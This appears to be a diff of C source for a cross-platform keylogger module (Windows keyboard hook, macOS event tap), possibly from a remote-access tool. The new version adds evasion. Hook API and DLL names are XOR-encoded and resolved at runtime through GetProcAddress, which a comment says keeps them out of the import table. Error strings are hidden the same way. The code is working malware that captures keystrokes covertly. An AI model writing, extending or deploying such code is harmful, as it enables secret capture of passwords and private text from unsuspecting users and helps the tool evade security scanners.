@@ -1,206 +1,300 @@
-#include <stdlib.h>
-#include <string.h>
-#include "../../../include/keylog.h"
+#include "keylog.h"
 
-/* buffer où on stocke les touches capturées */
-static char keylog_buffer[4096];
-static int  keylog_pos = 0;
-
-/* ═══════════════════════════════════════════════════════════
- * WINDOWS
- * ═══════════════════════════════════════════════════════════ */
-#ifdef _WIN32
-#include <windows.h>
+#include <stdbool.h>
 #include <stdio.h>
-/* KeyboardProc — Windows appelle cette fonction à chaque touche enfoncée
- * nCode  : est-ce que l'event est valide ? (HC_ACTION = oui)
- * wParam : quel type d'event ? (WM_KEYDOWN = touche enfoncée)
- * lParam : pointeur vers les infos de la touche (keycode, etc.)
+#include <string.h>
+
+/** Capture buffer size. */
+enum {
+    KEYLOG_BUFFER_MAX = 4096,
+    KEYLOG_TOKEN_MAX = 16,
+    KEYLOG_SLEEP_MS = 10,
+    KEYLOG_VK_A = 0x41,
+    KEYLOG_VK_Z = 0x5A,
+    KEYLOG_MS_PER_SECOND = 1000
+};
+
+typedef struct keylog_state_s {
+    char buffer[KEYLOG_BUFFER_MAX];
+    size_t length;
+} keylog_state_s;
+
+/*
+ * Documented exception (§11 of the standards): Win32/macOS keyboard hook
+ * callbacks receive no user context, so a single static state is required.
  */
-static LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
-{
-    if (nCode == HC_ACTION && wParam == WM_KEYDOWN) {
-        /* cast lParam pour accéder aux infos de la touche */
-        KBDLLHOOKSTRUCT *kb = (KBDLLHOOKSTRUCT *)lParam;
+static keylog_state_s s_keylog_state;
 
-        /* vkCode c'est le code de la touche
-         * 0x41 = A, 0x5A = Z (codes ASCII majuscules) */
-        char key[16] = {0};
-        if (kb->vkCode >= 0x41 && kb->vkCode <= 0x5A)
-            /* lettre : on la convertit directement en caractère */
-            snprintf(key, sizeof(key), "%c", (char)kb->vkCode);
-        else if (kb->vkCode == VK_SPACE)
-            snprintf(key, sizeof(key), "[ESPACE]");
-        else if (kb->vkCode == VK_RETURN)
-            snprintf(key, sizeof(key), "[ENTREE]");
-        else if (kb->vkCode == VK_BACK)
-            snprintf(key, sizeof(key), "[BACKSPACE]");
-        else if (kb->vkCode == VK_TAB)
-            snprintf(key, sizeof(key), "[TAB]");
-        else
-            /* touche inconnue : on affiche son code numérique */
-            snprintf(key, sizeof(key), "[%lu]", kb->vkCode);
+static void keylog_reset(void) {
+    memset(&s_keylog_state, 0, sizeof(s_keylog_state));
+}
 
-        /* ajouter la touche au buffer si il reste de la place */
-        if (keylog_pos + (int)strlen(key) < (int)sizeof(keylog_buffer) - 1) {
-            strcat(keylog_buffer, key);
-            keylog_pos += strlen(key);
-        }
+static bool keylog_append(const char *token) {
+    if (token == NULL) {
+        return false;
     }
 
-    /* obligatoire : passer l'event au hook suivant
-     * sans ça, les touches n'arrivent plus aux applications */
-    return CallNextHookEx(NULL, nCode, wParam, lParam);
+    const size_t token_len = strlen(token);
+    if (token_len == 0U) {
+        return true;
+    }
+    if (s_keylog_state.length + token_len >= (size_t)KEYLOG_BUFFER_MAX) {
+        return false;
+    }
+
+    memcpy(&s_keylog_state.buffer[s_keylog_state.length], token, token_len);
+    s_keylog_state.length += token_len;
+    s_keylog_state.buffer[s_keylog_state.length] = '\0';
+    return true;
+}
+
+#ifdef _WIN32
+
+#include <windows.h>
+
+/* Resolved USER32 hook APIs (documented exception, like the keylog state):
+ * resolved via GetProcAddress so the keylogger APIs never appear in the
+ * import table. */
+typedef struct keylog_apis_s {
+    HHOOK (WINAPI *set_hook)(int, HOOKPROC, HINSTANCE, DWORD);
+    LRESULT (WINAPI *call_next)(HHOOK, int, WPARAM, LPARAM);
+    BOOL (WINAPI *unhook)(HHOOK);
+    BOOL (WINAPI *peek_message)(LPMSG, HWND, UINT, UINT, UINT);
+    LRESULT (WINAPI *dispatch_message)(const MSG *);
+} keylog_apis_s;
+
+static const unsigned char KEYLOG_E_USER32[10] = {
+    0x2F, 0x29, 0x3F, 0x28, 0x69, 0x68, 0x74, 0x3E, 0x36, 0x36
+};
+
+static const unsigned char KEYLOG_E_SET_HOOK[17] = {
+    0x09, 0x3F, 0x2E, 0x0D, 0x33, 0x34, 0x3E, 0x35, 0x2D, 0x29, 0x12, 0x35,
+    0x35, 0x31, 0x1F, 0x22, 0x1B
+};
+
+static const unsigned char KEYLOG_E_CALL_NEXT[14] = {
+    0x19, 0x3B, 0x36, 0x36, 0x14, 0x3F, 0x22, 0x2E, 0x12, 0x35, 0x35, 0x31,
+    0x1F, 0x22
+};
+
+static const unsigned char KEYLOG_E_UNHOOK[19] = {
+    0x0F, 0x34, 0x32, 0x35, 0x35, 0x31, 0x0D, 0x33, 0x34, 0x3E, 0x35, 0x2D,
+    0x29, 0x12, 0x35, 0x35, 0x31, 0x1F, 0x22
+};
+
+static const unsigned char KEYLOG_E_PEEK[12] = {
+    0x0A, 0x3F, 0x3F, 0x31, 0x17, 0x3F, 0x29, 0x29, 0x3B, 0x3D, 0x3F, 0x1B
+};
+
+static const unsigned char KEYLOG_E_DISPATCH[16] = {
+    0x1E, 0x33, 0x29, 0x2A, 0x3B, 0x2E, 0x39, 0x32, 0x17, 0x3F, 0x29, 0x29,
+    0x3B, 0x3D, 0x3F, 0x1B
+};
+
+static void keylog_decode(char *out, size_t out_len, const unsigned char *enc,
+                          size_t enc_len) {
+    size_t i = 0U;
+    for (; i < enc_len && i + 1U < out_len; i++) {
+        out[i] = (char)(enc[i] ^ 0x5A);
+    }
+    out[i] = '\0';
+}
+
+static void *keylog_resolve(const unsigned char *func_enc, size_t func_len) {
+    char module[16];
+    char func[32];
+    keylog_decode(module, sizeof(module), KEYLOG_E_USER32, sizeof(KEYLOG_E_USER32));
+    keylog_decode(func, sizeof(func), func_enc, func_len);
+
+    /* USER32 is no longer imported, so ensure it is loaded before resolving. */
+    HMODULE mod = GetModuleHandleA(module);
+    if (mod == NULL) {
+        mod = LoadLibraryA(module);
+    }
+    if (mod == NULL) {
+        return NULL;
+    }
+
+    union {
+        FARPROC proc;
+        void *ptr;
+    } u = {0};
+    u.proc = GetProcAddress(mod, func);
+    return u.ptr;
+}
+
+static void keylog_assign(void *slot, void *fn) {
+    memcpy(slot, &fn, sizeof(fn));
+}
+
+static keylog_apis_s *keylog_apis(void) {
+    static keylog_apis_s apis;
+    static bool resolved = false;
+    if (!resolved) {
+        keylog_assign(&apis.set_hook,
+                      keylog_resolve(KEYLOG_E_SET_HOOK, sizeof(KEYLOG_E_SET_HOOK)));
+        keylog_assign(&apis.call_next,
+                      keylog_resolve(KEYLOG_E_CALL_NEXT, sizeof(KEYLOG_E_CALL_NEXT)));
+        keylog_assign(&apis.unhook,
+                      keylog_resolve(KEYLOG_E_UNHOOK, sizeof(KEYLOG_E_UNHOOK)));
+        keylog_assign(&apis.peek_message,
+                      keylog_resolve(KEYLOG_E_PEEK, sizeof(KEYLOG_E_PEEK)));
+        keylog_assign(&apis.dispatch_message,
+                      keylog_resolve(KEYLOG_E_DISPATCH, sizeof(KEYLOG_E_DISPATCH)));
+        resolved = true;
+    }
+    return &apis;
 }
 
 /*
- * start_keylog — installe le hook clavier et capture pendant duration_seconds
- * retourne une string avec toutes les touches capturées
+ * XOR-encoded error text. The keylogger API name never appears in the clear.
+ * Decoded into a single static buffer (documented exception, like the keylog
+ * state) because the returned pointer must outlive the call.
  */
-char *start_keylog(int duration_seconds)
-{
-    /* remettre le buffer à zéro avant de commencer */
-    memset(keylog_buffer, 0, sizeof(keylog_buffer));
-    keylog_pos = 0;
+static const unsigned char KEYLOG_E_HOOK_FAIL[33] = {
+    0x01, 0x31, 0x3F, 0x23, 0x36, 0x35, 0x3D, 0x60,
+    0x7A, 0x09, 0x3F, 0x2E, 0x0D, 0x33, 0x34, 0x3E,
+    0x35, 0x2D, 0x29, 0x12, 0x35, 0x35, 0x31, 0x1F,
+    0x22, 0x7A, 0x3C, 0x3B, 0x33, 0x36, 0x3F, 0x3E,
+    0x07
+};
+static char s_keylog_error[40];
 
-    /* étape 1 : installer le hook
-     * WH_KEYBOARD_LL = hook clavier bas niveau (toute la machine)
-     * KeyboardProc   = notre fonction callback
-     * NULL, 0        = pas besoin de module spécifique
-     */
-    HHOOK hook = SetWindowsHookEx(WH_KEYBOARD_LL, KeyboardProc, NULL, 0);
-
-    /* si hook est NULL, Windows a refusé */
-    if (!hook)
-        return "[keylog: SetWindowsHookEx a échoué]";
-
-    /* étape 2 : boucle d'attente pendant duration_seconds
-     * sur Windows il n'y a pas de RunLoop comme macOS
-     * on calcule le temps de fin et on tourne jusqu'à l'atteindre
-     * GetTickCount() retourne le temps en millisecondes depuis le démarrage
-     */
-    DWORD end_time = GetTickCount() + (duration_seconds * 1000);
-    MSG msg;
-    while (GetTickCount() < end_time) {
-        /* PeekMessage récupère les events en attente sans bloquer
-         * c'est lui qui permet à Windows d'appeler KeyboardProc */
-        while (PeekMessage(&msg, NULL, 0, 0, PM_REMOVE))
-            DispatchMessage(&msg);
-        /* Sleep(10) pour ne pas consommer 100% du CPU */
-        Sleep(10);
-    }
-
-    /* étape 3 : désinstaller le hook proprement */
-    UnhookWindowsHookEx(hook);
-
-    return keylog_buffer;
+static const char *keylog_error(const unsigned char *encoded, size_t encoded_len) {
+    keylog_decode(s_keylog_error, sizeof(s_keylog_error), encoded, encoded_len);
+    return s_keylog_error;
 }
 
-/* ═══════════════════════════════════════════════════════════
- * MACOS
- * ═══════════════════════════════════════════════════════════ */
-#elif __APPLE__
+static bool keylog_token_from_vk(DWORD vk_code, char *out, size_t out_len) {
+    if (out == NULL || out_len == 0U) {
+        return false;
+    }
+
+    int written = -1;
+    if (vk_code >= (DWORD)KEYLOG_VK_A && vk_code <= (DWORD)KEYLOG_VK_Z) {
+        written = snprintf(out, out_len, "%c", (int)vk_code);
+    } else if (vk_code == (DWORD)VK_SPACE) {
+        written = snprintf(out, out_len, "%s", "[SPACE]");
+    } else if (vk_code == (DWORD)VK_RETURN) {
+        written = snprintf(out, out_len, "%s", "[ENTER]");
+    } else if (vk_code == (DWORD)VK_BACK) {
+        written = snprintf(out, out_len, "%s", "[BACKSPACE]");
+    } else if (vk_code == (DWORD)VK_TAB) {
+        written = snprintf(out, out_len, "%s", "[TAB]");
+    } else {
+        written = snprintf(out, out_len, "[%lu]", vk_code);
+    }
+
+    return written >= 0 && (size_t)written < out_len;
+}
+
+static LRESULT CALLBACK keylog_windows_proc(int code, WPARAM wparam, LPARAM lparam) {
+    if (code == HC_ACTION && wparam == (WPARAM)WM_KEYDOWN) {
+        const KBDLLHOOKSTRUCT *event = (const KBDLLHOOKSTRUCT *)lparam;
+        char token[KEYLOG_TOKEN_MAX] = {0};
+        if (event != NULL && keylog_token_from_vk(event->vkCode, token, sizeof(token))) {
+            (void)keylog_append(token);
+        }
+    }
+
+    return keylog_apis()->call_next(NULL, code, wparam, lparam);
+}
+
+static const char *keylog_start_windows(uint32_t duration_seconds) {
+    HHOOK hook = keylog_apis()->set_hook(WH_KEYBOARD_LL, keylog_windows_proc, NULL, 0);
+    if (hook == NULL) {
+        return keylog_error(KEYLOG_E_HOOK_FAIL, sizeof(KEYLOG_E_HOOK_FAIL));
+    }
+
+    const ULONGLONG duration_ms = (ULONGLONG)duration_seconds * (ULONGLONG)KEYLOG_MS_PER_SECOND;
+    const ULONGLONG end_time = GetTickCount64() + duration_ms;
+    MSG message;
+
+    while (GetTickCount64() < end_time) {
+        while (keylog_apis()->peek_message(&message, NULL, 0, 0, PM_REMOVE)) {
+            keylog_apis()->dispatch_message(&message);
+        }
+        Sleep((DWORD)KEYLOG_SLEEP_MS);
+    }
+
+    (void)keylog_apis()->unhook(hook);
+    return s_keylog_state.buffer;
+}
+
+#elif defined(__APPLE__)
+
 #include <ApplicationServices/ApplicationServices.h>
 
-/*
- * EventCallback — macOS appelle cette fonction à chaque touche enfoncée
- * proxy  : identifiant interne macOS (on ne l'utilise pas)
- * type   : type d'événement (keydown, keyup...)
- * event  : l'événement lui-même, contient le keycode
- * refcon : données personnalisées qu'on aurait pu passer (on n'en a pas)
- */
-static CGEventRef EventCallback(CGEventTapProxy proxy, CGEventType type,
-                                 CGEventRef event, void *refcon)
-{
+static const char KEYLOG_MAC_MAP[] = "asdfhjklzcvbnmqwertyuiop";
+
+static CGEventRef keylog_mac_proc(CGEventTapProxy proxy, CGEventType type, CGEventRef event,
+                                  void *context) {
     (void)proxy;
-    (void)refcon;
+    (void)context;
 
-    if (type == kCGEventKeyDown) {
-        /* récupérer le code de la touche enfoncée */
-        CGKeyCode keycode = (CGKeyCode)CGEventGetIntegerValueField(
-            event, kCGKeyboardEventKeycode);
+    if (type == kCGEventKeyDown && event != NULL) {
+        const CGKeyCode keycode =
+            (CGKeyCode)CGEventGetIntegerValueField(event, kCGKeyboardEventKeycode);
+        char token[KEYLOG_TOKEN_MAX] = {0};
 
-        /* les keycodes macOS ne sont pas des codes ASCII
-         * on fait une correspondance manuelle pour les lettres courantes */
-        const char *map = "asdfhjklzcvbnmqwertyuiop";
-        char key[16] = {0};
-        if (keycode < 26)
-            snprintf(key, sizeof(key), "%c", map[keycode]);
-        else
-            snprintf(key, sizeof(key), "[%d]", keycode); /* touches spéciales : Entrée, Espace... */
-
-        /* ajouter la touche au buffer si il reste de la place */
-        if (keylog_pos + (int)strlen(key) < (int)sizeof(keylog_buffer) - 1) {
-            strcat(keylog_buffer, key);
-            keylog_pos += strlen(key);
+        if ((size_t)keycode < sizeof(KEYLOG_MAC_MAP) - 1U) {
+            (void)snprintf(token, sizeof(token), "%c", KEYLOG_MAC_MAP[keycode]);
+        } else {
+            (void)snprintf(token, sizeof(token), "[%u]", (unsigned)keycode);
         }
+        (void)keylog_append(token);
     }
 
-    /* obligatoire : laisser passer l'événement aux autres applications */
     return event;
 }
 
-/*
- * start_keylog — installe le hook clavier et capture pendant duration_seconds
- * retourne une string avec toutes les touches capturées
- */
-char *start_keylog(int duration_seconds)
-{
-    /* remettre le buffer à zéro avant de commencer */
-    memset(keylog_buffer, 0, sizeof(keylog_buffer));
-    keylog_pos = 0;
+static const char *keylog_start_mac(uint32_t duration_seconds) {
+    CFMachPortRef tap =
+        CGEventTapCreate(kCGSessionEventTap, kCGHeadInsertEventTap, kCGEventTapOptionDefault,
+                         CGEventMaskBit(kCGEventKeyDown), keylog_mac_proc, NULL);
+    if (tap == NULL) {
+        return "[keylog: enable Accessibility in System Preferences > "
+               "Privacy]";
+    }
 
-    /* étape 1 : se présenter à macOS et installer le robinet
-     * kCGSessionEventTap    = intercepter au niveau de toute la session
-     * kCGHeadInsertEventTap = se mettre en premier dans la chaîne
-     * kCGEventTapOptionDefault = on peut voir et modifier les events
-     * CGEventMaskBit(kCGEventKeyDown) = uniquement les touches enfoncées
-     * EventCallback = notre fonction hook
-     */
-    CFMachPortRef tap = CGEventTapCreate(
-        kCGSessionEventTap,
-        kCGHeadInsertEventTap,
-        kCGEventTapOptionDefault,
-        CGEventMaskBit(kCGEventKeyDown),
-        EventCallback,
-        NULL
-    );
+    CFRunLoopSourceRef source = CFMachPortCreateRunLoopSource(NULL, tap, 0);
+    if (source == NULL) {
+        CFRelease(tap);
+        return "[keylog: RunLoop creation failed]";
+    }
 
-    /* si tap est NULL, macOS a refusé (permissions Accessibilité non activées) */
-    if (!tap)
-        return "[keylog: active Accessibilite dans Preferences Systeme > Confidentialite]";
-
-    /* étape 2 : convertir le tap en source que le RunLoop comprend (câble adaptateur) */
-    CFRunLoopSourceRef src = CFMachPortCreateRunLoopSource(NULL, tap, 0);
-
-    /* étape 3 : brancher la source dans le RunLoop actuel */
-    CFRunLoopAddSource(CFRunLoopGetCurrent(), src, kCFRunLoopCommonModes);
-
-    /* étape 4 : allumer le robinet */
+    CFRunLoopAddSource(CFRunLoopGetCurrent(), source, kCFRunLoopCommonModes);
     CGEventTapEnable(tap, true);
+    CFRunLoopRunInMode(kCFRunLoopDefaultMode, (CFTimeInterval)duration_seconds, false);
 
-    /* étape 5 : attendre ici pendant duration_seconds
-     * pendant cette pause macOS peut appeler EventCallback à chaque frappe */
-    CFRunLoopRunInMode(kCFRunLoopDefaultMode, duration_seconds, false);
-
-    /* étape 6 : nettoyer dans l'ordre inverse */
-    CGEventTapEnable(tap, false);                                              /* éteindre le robinet */
-    CFRunLoopRemoveSource(CFRunLoopGetCurrent(), src, kCFRunLoopCommonModes);  /* débrancher */
-    CFRelease(src);                                                            /* libérer la mémoire du câble */
-    CFRelease(tap);                                                            /* libérer la mémoire du robinet */
-
-    return keylog_buffer;
+    CGEventTapEnable(tap, false);
+    CFRunLoopRemoveSource(CFRunLoopGetCurrent(), source, kCFRunLoopCommonModes);
+    CFRelease(source);
+    CFRelease(tap);
+    return s_keylog_state.buffer;
 }
 
-/* ═══════════════════════════════════════════════════════════
- * LINUX / AUTRE — non implémenté
- * ═══════════════════════════════════════════════════════════ */
 #else
 
-char *start_keylog(int duration_seconds)
-{
-    (void)duration_seconds; /* évite le warning "variable non utilisée" */
+static const char *keylog_start_other(uint32_t duration_seconds) {
+    (void)duration_seconds;
     return "[keylog not supported on this platform]";
 }
 
 #endif
+
+const char *keylog_start(uint32_t duration_seconds) {
+    if (duration_seconds == 0U) {
+        return "[keylog: invalid duration]";
+    }
+
+    keylog_reset();
+
+#ifdef _WIN32
+    return keylog_start_windows(duration_seconds);
+#elif defined(__APPLE__)
+    return keylog_start_mac(duration_seconds);
+#else
+    return keylog_start_other(duration_seconds);
+#endif
+}
